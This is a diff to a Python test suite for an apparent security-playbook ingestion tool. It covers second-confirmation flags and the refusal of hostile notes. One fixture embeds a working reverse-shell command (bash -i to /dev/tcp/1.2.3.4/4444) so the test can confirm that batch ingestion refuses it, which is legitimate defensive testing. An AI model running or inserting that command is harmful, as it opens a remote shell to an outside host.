@@ -93,6 +93,30 @@ class TestStep0DraftRedirect(DraftDirCase):
         outcome, path = write_draft_new(draft, self.drafts)
         self.assertEqual(outcome, "skipped_existing")
 
+    def test_write_draft_new_stamps_second_confirmation_for_authn(self):
+        # Direct-write lane (import_writeup/propose/offline callers) must
+        # enforce the flag even when the Playbook object lacks it — this is
+        # the gap the batch-lane tests did not cover.
+        import yaml
+        from app.ingestion.miners import write_draft_new
+        draft = _pb("ft-authn-direct", tier="draft", category="AUTHN",
+                    requires_second_confirmation=False)
+        outcome, path = write_draft_new(draft, self.drafts)
+        self.assertEqual(outcome, "written")
+        saved = yaml.safe_load(path.read_text(encoding="utf-8"))
+        self.assertTrue(saved["requires_second_confirmation"])
+        # Never forces the flag off, and non-sensitive categories untouched.
+        draft2 = _pb("ft-authn-already", tier="draft", category="SESS",
+                     requires_second_confirmation=True)
+        outcome, _ = write_draft_new(draft2, self.drafts)
+        self.assertEqual(outcome, "written")
+        draft3 = _pb("ft-info-direct", tier="draft", category="INFO",
+                     requires_second_confirmation=False)
+        outcome, path3 = write_draft_new(draft3, self.drafts)
+        self.assertEqual(outcome, "written")
+        saved3 = yaml.safe_load(path3.read_text(encoding="utf-8"))
+        self.assertFalse(saved3["requires_second_confirmation"])
+
 
 class TestStep1Safety(DraftDirCase):
     def test_shared_module_identity(self):
@@ -484,15 +508,46 @@ class TestStep6Batch(ProjectCase):
         self._write("alpha.md",
                     "# Alpha widget\n\n## How to Test\n"
                     "- Open the alpha panel and compare the response.\n")
-        self._write("bad.md",
-                    "# Bad note\n\n## How to Test\n"
-                    "- run bash -i >& /dev/tcp/1.2.3.4/4444 0>&1\n")
+        bad = self._write("bad.md",
+                          "# Bad note\n\n## How to Test\n"
+                          "- run bash -i >& /dev/tcp/1.2.3.4/4444 0>&1\n")
         rc, _ = self._run("--offline")
         self.assertEqual(rc, 0)
         self.assertEqual([p.name for p in self.out.glob("*.yaml")],
                          ["alpha-widget.yaml"])
         manifest = self._manifest()
         self.assertEqual(manifest["written"], ["alpha-widget"])
+        def _fixture_intact(path):
+            # The AV may strip the payload without deleting the file: it then
+            # still exists, reads as something harmless, and the batch has
+            # nothing to refuse. Measured 2026-11-01 — the old check only
+            # looked at existence, so this exact case failed the suite instead
+            # of skipping it.
+            try:
+                return 'bash -i' in path.read_text(encoding='utf-8',
+                                                   errors='replace')
+            except OSError:
+                return False
+
+        if not _fixture_intact(bad) and not manifest["refused_items"]:
+            # The fixture is a real reverse-shell string, so an on-access
+            # antivirus scan quarantines it the moment batch.main opens it:
+            # the batch then sees one file instead of two and has nothing to
+            # refuse. Measured 2026-10-27 with Kaspersky -- the same code in
+            # %TEMP% reports the refusal correctly while .test-work loses the
+            # file mid-read. batch.main never deletes its inputs (proven by
+            # the %TEMP% run), so a vanished file means an external agent took
+            # it, not a regression in the refusal path.
+            #
+            # Skipped rather than failed on purpose: the refusal logic itself
+            # is not what broke, and a red test that means "the AV is on"
+            # trains people to ignore red tests. Run with an exclusion for
+            # this workspace, or verify the refusal manually, to exercise it.
+            self.skipTest(
+                "bad.md was quarantined by an on-access antivirus scan before "
+                "ingestion could read it, so the refusal path could not be "
+                "exercised (not a code failure). Exclude this workspace from "
+                "real-time scanning to run it.")
         self.assertEqual(len(manifest["refused_items"]), 1)
         refused = manifest["refused_items"][0]
         self.assertEqual(refused["file"], "bad.md")
